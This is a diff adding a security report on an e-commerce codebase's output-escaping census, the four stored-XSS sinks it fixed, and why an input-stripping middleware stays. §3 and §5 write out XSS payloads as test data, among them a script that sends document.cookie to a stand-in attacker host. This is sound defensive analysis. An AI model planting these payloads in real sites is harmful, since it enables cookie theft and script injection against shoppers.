@@ -1,0 +1,284 @@
+# J43 / `GAP-370` — the output-escaping census, and why the `xss` strip has not been removed
+
+**Date:** 2026-11-30. **Branch:** `ws/p8-j48`. **Nothing is deployed.**
+
+The owner's decision of 2026-11-30, verbatim:
+
+> **J43 — Replace the strip with escaping on output.** Stop mutating stored data: let the input
+> through intact and rely on escaping at the point of display. Do it **behind a census proving every
+> affected surface escapes on output before removing the strip**, plus tests for the exact strings
+> measured. It needs independent review, which the integrator will run.
+
+The census was executed first, as instructed. **Its answer is no**, and this document is that
+answer, what was done about the part that is fixable, and the one thing the owner now has to settle
+before the strip can go. `App\Http\Middleware\XSS` is **unchanged**.
+
+---
+
+## 1. The answer, in one table
+
+| | |
+|---|---|
+| Blade files in the three rendered trees | **1,358** |
+| …of which hold a raw print at all | **497** |
+| raw-print sites (`{!! !!}`, `<?=`, `<?php echo`) | **2,357** |
+| safe by shape (`Form::`/`Html::`, `e()`, `RichText::clean()`, a translated literal, a paginator render) | **1,979** |
+| named in the inventory with a disposition | **378** |
+| **of those, the 144 that render typed input without escaping it** | **144** |
+| …accidental, first-party, no design reason | **0** — four were found and all four are closed |
+| …the rich-text feature, by design (`R`) | **19** |
+| …code the merchant or operator supplies on purpose (`C`) | **60** |
+| …a vendored module's own sink (`M`) | **65** |
+
+The remaining 234 dispositions are the ones that do escape, or that print nothing anybody typed:
+`T` 71 (a theme setting, refused at the writer), `E` 44 (escaped where the value is built), `V` 34
+(a rendered Blade view whose own prints are in this census), `J` 30 (`json_encode` into a script),
+`L` 30 (a library's own markup), `S` 15 (a server-made value) and `F` 10 (a flashed message). Every
+one of these figures is asserted in `UnescapedOutputCensusTest::test_the_totals_this_file_states_are_the_measured_ones`.
+
+The census is executable: `tests/Unit/Security/UnescapedOutputCensusTest` over
+`tests/Support/Security/UnescapedOutputCensus`. Every figure above is asserted there, in both
+directions — a new raw print with no disposition fails it, and so does an inventory entry that no
+longer prints raw. The exact test and assertion counts are in §9, from the run, rather than quoted
+here where they would go stale on the next assertion added.
+
+---
+
+## 2. How it was built, and the three ways it could have been wrong
+
+**The safe set is enumerated, not the dangerous one.** CLAUDE.md §3: a list of dangerous spellings
+is always short by the one nobody thought of — a concatenation census keyed on `'literal' . $var`
+reported one dynamic raw-SQL site where there were fifteen. So `UnescapedOutputCensus::safeShapes()`
+whitelists the expression shapes that are safe *because of what they are*, and every other
+expression is unsafe **by default** and has to be named with a disposition. `{!! $review->description !!}`
+could not pass by looking like its neighbours.
+
+**All three rendered trees, and both spellings.** `resources/views/`, `themes/` (whose views win via
+`Theme::set()` → `prependLocation()`) and `packages/workdo/` — which must not be edited but is
+rendered. Both `{!! !!}` and the PHP short echo, because `NoRawShortEchoInPanelViewsTest` records a
+first census that counted `{!!` alone and missed the store's colour being printed into the admin
+layout's `<style>`.
+
+**A census that reads comments bit while this one was being written.** The first draft reported a
+site with an **empty expression** in `components/ss/chip.blade.php`, because a PHP comment there
+explains that *"the value is numeric via `round()`, so `{!! !!}` carries no injection"* — the census
+had found the sentence saying the site was safe. The source is now read through
+`Tests\Support\StripsSourceComments`, the shared stripper, rather than a tenth private copy of one.
+
+**Teeth, proved both ways.** A throwaway view printing `{!! $product->name !!}` was reported by name;
+the same print inside a `{{-- --}}` comment was not. Mutation: four of five killed (drop a view
+tree, drop the `<?=` spelling, whitelist any bare variable as safe, bypass the comment stripper).
+The survivor is equivalent on this tree — widening the translation rule to accept a variable key
+changes nothing, because no site has that shape.
+
+**What it deliberately does not cover**, because two ratchets already do and two lists cannot both
+stay true: a yajra DataTable's `rawColumns()` (`tests/Unit/Security/DataTableRawColumnsTest`, 73 raw
+cells each with a stated reason) and markup built in PHP and handed to a view (`PosController`,
+`MenuBuilderEscapesStoredValuesTest`, `ReportChartsEscapeSeriesNamesTest`). `@json(...)` is not a
+raw print: Blade compiles it with `JSON_HEX_TAG|JSON_HEX_AMP|JSON_HEX_APOS|JSON_HEX_QUOT`.
+
+---
+
+## 3. The four defects the census found, all closed
+
+None of the four is *caused* by the strip, and none of them was *prevented* by it — see §5. Each is
+a live stored-XSS path in its own right, fixed with a failing test first in
+`tests/Feature/Security/StorefrontFreeTextEscapingTest`.
+
+| # | sink | who writes it | who reads it |
+|---|---|---|---|
+| 1 | `themes/stylique/views/main_file.blade.php` printed `$review->description` raw | a **shopper**, through `POST api/{slug}/add-review` (`ApiController::add_review()`), or the merchant through a plain `Form::textarea` | every visitor to the store's **home page** |
+| 2 | `themes/techzonix/views/main_file.blade.php` printed the same column raw | the same | the same |
+| 3 | `resources/views/front_end/pages/faq.blade.php` printed `$detail->answer` raw | the merchant or staff, through `Form::textarea` | every visitor to the FAQ page |
+| 4 | `App\Models\ProductVariant::variantlist()` concatenated a `ProductAttribute::name` and a variant value into `<p><strong>` with no escaping | the merchant or any staff member holding the attribute permission | shoppers, in the cart, the cart sidebar, the checkout, the order detail, the order-list filter and the refund page — and the merchant, in their own order detail |
+
+**`themes/greentic` prints the identical review column with `{{ }}`.** That is both the evidence that
+1 and 2 are an accident rather than a rich-text decision, and the shape of the fix. `config('theme.active')`
+is **stylique**, so a store with an empty `theme_id` renders the affected copy (CLAUDE.md §6).
+
+**Measured before the fix**, by the test, not by reading:
+
+```
+<div class="cart-variable"><p><strong><img src=x onerror=confirm(1)>:</strong> <img src=x onerror=confirm(1)></p></div>
+```
+
+**Number 4's escape is in the helper, not in the views**, for the reason `CategoryTreeEscapingTest`
+gives for `buildCategoryTree()`: the returned string is part markup by design, so a view cannot
+escape it without printing `<strong>` as text in every cart — and the helper is the only place that
+reaches the two vendored `SkipCart` views, which must not be edited.
+
+---
+
+## 4. What is left, and why it is not an escaping bug
+
+The 144 sites that still render typed input without escaping it are **three design decisions**:
+
+**`R` — rich text (19 sites).** A product's `description`, `specification` and `detail`, a CMS
+page's `page_content`, a blog's `content` and `short_description`, the `summernote` sections of the
+terms and privacy pages, the e-mail templates' `$content` and `$mail_header`, and the bank-transfer
+instructions on an order. The product edits these with a rich-text editor and renders them as HTML.
+This is `P1-SEC-80 §h` finding **C-5**, already recorded as *"the owner's decision, next to
+`storecss`/`storejs`"*: `RichText::clean()` exists and is used only for support tickets.
+
+**`C` — code the merchant or operator supplies on purpose (60 sites).** `storecss`, `storejs`,
+`admin_css`, `admin_js`, the pixel/analytics snippets printed by `<?= $script ?>` in all four
+storefront layouts, `custom_html` in twenty-one Marketing card themes, and the Tawk.to and Wizzchat
+widget snippets. A control here is a product decision about whether merchants may inject code at
+all, not an escaping fix. **And the strip is actively harmful on these**: a merchant's own
+JavaScript containing `alert(` or `javascript:` is silently mangled, which breaks their storefront
+with no error.
+
+**`M` — a vendored module's own sink (65 sites).** `Helpdesk` ticket and reply descriptions (the
+host's own overrides under `resources/views/vendor/helpdesk/` do use `RichText::clean()`),
+`LandingPage`'s operator-written marketing prose, `Marketing`'s appointment and contact notes and
+`$store->industry`, `ProductBarCode`'s merchant-written barcode value and colour, `ProductCompare`
+and `ProductCatelog` product descriptions. These are in `packages/workdo/` and must not be edited; a
+host-side override is the only route. **These sites are not gated by activation (see
+`docs/security/J43-DISPOSITION-M-CORRECTION.md`). For the 49 `LandingPage` sites the control is
+the WRITER, not the renderer: `GAP-391` made every one of that module's 258 unclassified routes
+`operator` in `App\Support\ModuleRouteManifest`, so only the platform operator can put text into
+these rows. That is an authorization control over who may write platform content, NOT an escaping
+control, and the escaping question for these sites stays open with the rest of `M`.**
+
+**`T` — theme settings (71 sites) do NOT block**, and the distinction matters. They are printed raw,
+but they are **refused at the writer**: `ThemeConfigurationService::writeSettings()` runs
+`App\Support\Theme\ThemeSettingValidator`, which rejects markup, event handlers and executable URL
+schemes per the type the theme declares for the field. The control there is the writer, and it is a
+different control from the strip — removing the strip does not touch it.
+
+---
+
+## 5. The strip is not what protects any of them
+
+Measured, executed in `UnescapedOutputCensusTest`:
+
+- `XSS::STRIPPED_SUBSTRINGS` is `['&lt;', '&gt;', 'javascript', 'alert']`, applied with
+  `str_replace` — **case-sensitive**, and the two entity needles are **dead code**, because
+  `htmlspecialchars_decode()` runs first and leaves no `&lt;` to match.
+- Six real payloads reach the page **byte-for-byte unchanged** today:
+  `<img src=x onerror=confirm(1)>`, `<svg onload=print()>`, `<a href="JavaScript:confirm(1)">`,
+  `<script>fetch("//evil.example?c="+document.cookie)</script>`, `<img src=x onerror=Alert(1)>`.
+- On one shape the middleware is **worse than nothing**:
+  `&lt;iframe srcdoc="&lt;script&gt;confirm(1)&lt;/script&gt;"&gt;` is stored as
+  `<iframe srcdoc="<script>confirm(1)</script>">`. The component named `XSS` manufactures the
+  injection. `&lt;script&gt;alert(1)&lt;/script&gt;` is stored as `<script>(1)</script>` — the tags
+  live, the word `alert` deleted.
+
+So at every `R`, `C` and `M` site the exposure is identical with or without the strip. What the
+strip changes is an attacker's **spelling**, not their capability — which is why its removal is a
+decision about stored data rather than a security regression, and why §3's four sinks are findings
+in their own right and were not "masked" by it.
+
+---
+
+## 6. Why the strip was not removed, and the one thing the owner has to settle
+
+The owner's condition is *"a census proving every affected surface escapes on output"*. As worded it
+**cannot be satisfied**, and no amount of view editing will change that: this product renders
+merchant rich text and merchant-supplied code as HTML **on purpose**. The accidental surfaces are
+closed; the by-design ones are a feature.
+
+So J43 needs one ruling, and it is narrow:
+
+> **Are the rich-text feature (`R`), merchant- and operator-supplied code (`C`) and the vendored
+> module sinks (`M`) excluded from "every affected surface"?**
+
+- **If yes** — the precondition is met and the removal is mechanical; §7 is the recipe.
+- **If no** — the strip stays, and the work that would close them is *not* a J43 change: it is a
+  sanitiser on the rich-text writers (C-5), a decision about whether merchants may supply code at
+  all, and a host-side override per vendored module. Each is larger than this task and two are
+  product decisions.
+
+The honest summary of the risk either way: removing the strip restores exactly the lowercase words
+`javascript` and `alert` to stored values, at sinks where `onerror=confirm(1)` already works. It
+also closes the decode, which is the one place the middleware creates markup that was not there.
+
+---
+
+## 7. The removal recipe, for when the ruling comes
+
+1. In `App\Http\Middleware\XSS::handle()`, delete the `array_walk_recursive` sweep and the
+   `$request->merge($input)` that follows it — the decode included, which is what *"let the input
+   through intact"* means. **Keep the `super admin` pending-migration gate**: it is a setup check,
+   `SecurityTestCase::satisfyUpdaterGate()` exists for it, and removing it reddens unrelated suites.
+   `XssStripMutatesMerchantProseTest::test_the_updater_gate_is_still_the_first_thing_the_middleware_does`
+   is there so that cannot happen silently.
+2. Invert `tests/Feature/Security/XssStripMutatesMerchantProseTest`: the seven corrupted strings
+   become round-trips. The file already asserts today that the decode is a no-op on all twelve, so
+   the inversion is `assertSame($typed, $stored)` and nothing else.
+3. Delete the five `->withoutMiddleware('xss')` exemptions in `routes/web.php` —
+   `platform.site_content.update`, `platform.feature_control.{state,target,pilot}` and
+   `platform.maintenance.apply` — and the paragraphs of route comment that explain the strip. They
+   were GAP-370's option (c), the route-by-route one the register calls the worst of the three.
+   `XssStripMutatesMerchantProseTest::test_the_route_by_route_exemptions_are_the_five_known_ones`
+   pins the set in both directions, so this step cannot be half-done. **Note that removing an
+   exemption restores the updater gate on those five POST routes**; it can only fire for a
+   `super admin` with a pending migration, who could not have reached the screen that posts to them.
+4. `CredentialSanitisationTest` and `XssInputSanitizerProposalTest` both measure the live sweep
+   through `XSS::STRIPPED_SUBSTRINGS`. The first becomes moot (nothing is rewritten, so nothing
+   needs exempting) and the second's §4 ratchet has to be rewritten, which its own docblock already
+   says. Neither may be deleted to get green.
+5. Decide `App\Support\Security\XssInputSanitizerProposal`'s fate in the same change. It is the
+   2026-11-07 repair proposal, nothing calls it, and with the strip gone it is either the
+   replacement or it is dead code. J43 as answered says *escaping on output*, so it is dead code —
+   but deleting it is a separate, stated act, not a side effect.
+
+---
+
+## 8. What this does not close
+
+| open item | state |
+|---|---|
+| The strip itself. `GAP-370` stays **OPEN** | the owner's ruling in §6 |
+| `R` (19 sites) — a sanitiser on the rich-text writers | `P1-SEC-80 §h` C-5, the owner's |
+| `C` (60 sites) — whether merchants may supply CSS/JS/pixel code at all | a product decision, the owner's |
+| `M` (65 sites) — the vendored modules' own sinks; each needs a host-side override | read, not executed. `P1-SEC-75 §f` and `P1-SEC-80 §h` already carry the class as leads |
+| The four fixes are **source-and-value level**: the three views are checked through the real Blade compiler and `variantlist()` by its return value. **No browser ran**, and no rendered storefront page was driven end to end | `RichText`'s own gate (`verify-rich-text-in-chromium.php`) is the pattern if a browser lens is wanted |
+| **Ten of the 378 dispositions are `F`, classified from the sink** — a flashed session message. The flashes these print are application sentences and validator messages; a controller that flashed request text or an exception message into one would be a finding this census cannot see from the view. `P1-SEC-75` **INT-2** is the known instance (a module layout printing a flash inside a single-quoted JS string) and is recorded there as latent | a lead, unchanged by this |
+| A yajra DataTable's `rawColumns()` and markup built in PHP are deliberately outside this census | `DataTableRawColumnsTest`, `MenuBuilderEscapesStoredValuesTest`, `ReportChartsEscapeSeriesNamesTest` |
+| Nothing is deployed, and no migration is involved | the owner's |
+
+---
+
+## 9. Evidence, from the runs
+
+| | |
+|---|---|
+| `tests/Unit/Security/UnescapedOutputCensusTest` | **14 tests, 4,034 assertions** |
+| `tests/Feature/Security/XssStripMutatesMerchantProseTest` | **17 tests, 48 assertions** |
+| `tests/Feature/Security/StorefrontFreeTextEscapingTest` | **7 tests, 19 assertions** — 5 of them failing before the fixes |
+| `--testsuite=Unit` | **7,501 passed, 1 skipped** — the branch adds the census's 14 to a 7,487 baseline |
+| `--testsuite=Contract` | **70 passed** |
+| `tests/Feature/Security` | **7,303 passed, 1 skipped** |
+| `tests/Feature/Merchant` | **1,235 passed** |
+| `tests/Unit/Governance` | **47 passed** |
+
+The two Feature figures were measured with the final test COUNTS in place; a later polish pass
+changed assertion counts in the two new files (the sink test compiles the raw view rather than the
+comment-stripped source, which is what Blade actually compiles) and added no test, so the counts
+above stand and the assertion totals for those two files are the ones in the first three rows.
+
+**Revert-and-redden.** Each of the four fixes reverted alone reddens only its own case (`variantlist`
+reddens two, because the second case asserts that an ordinary `Size & Fit` still renders).
+
+**Mutation.** The census: five mutants, four killed — drop a view tree (2 red), drop the `<?=`
+spelling (3 red), whitelist any bare variable as safe (2 red), bypass the comment stripper (2 red).
+The survivor is **equivalent on this tree**: widening the translation rule to accept a variable key
+changes nothing, because no site has that shape. The strings pin: four mutants, four killed — remove
+the strip (9 red), make it case-insensitive (6 red), drop `xss` from a panel route group (1 red), add
+a sixth `withoutMiddleware('xss')` (1 red). The fixes: three mutants, three killed — escape the
+attribute name but not the variant value, `strip_tags` instead of `e()`, and the FAQ answer back to
+`{!! !!}`.
+
+**Teeth.** A throwaway view printing `{!! $product->name !!}` was reported by name; the same print
+inside a `{{-- --}}` comment was not, and the escaped `{{ }}` form was not. Both runs are the reason
+the census reads its source through `Tests\Support\StripsSourceComments`.
+
+**And the comments added beside the four fixes cannot satisfy anything.** Each fix carries a Blade
+comment explaining what it replaced, which is how a census gets fooled (CLAUDE.md §3, eight
+instances). Two checks: the three edited views were compiled through the application's own Blade
+compiler and the output `php -l`'d, all three clean, because `storeUncompiledBlocks()` runs before
+`compileComments()` and a directive name inside a comment has produced three HTTP 500s in this
+repository; and the FAQ echo was put back to `{!! !!}` **with its explanatory comment left in
+place** — the test still failed, because `compileComments()` runs before `compileEchos()` and the
+test reads compiler output rather than source text.
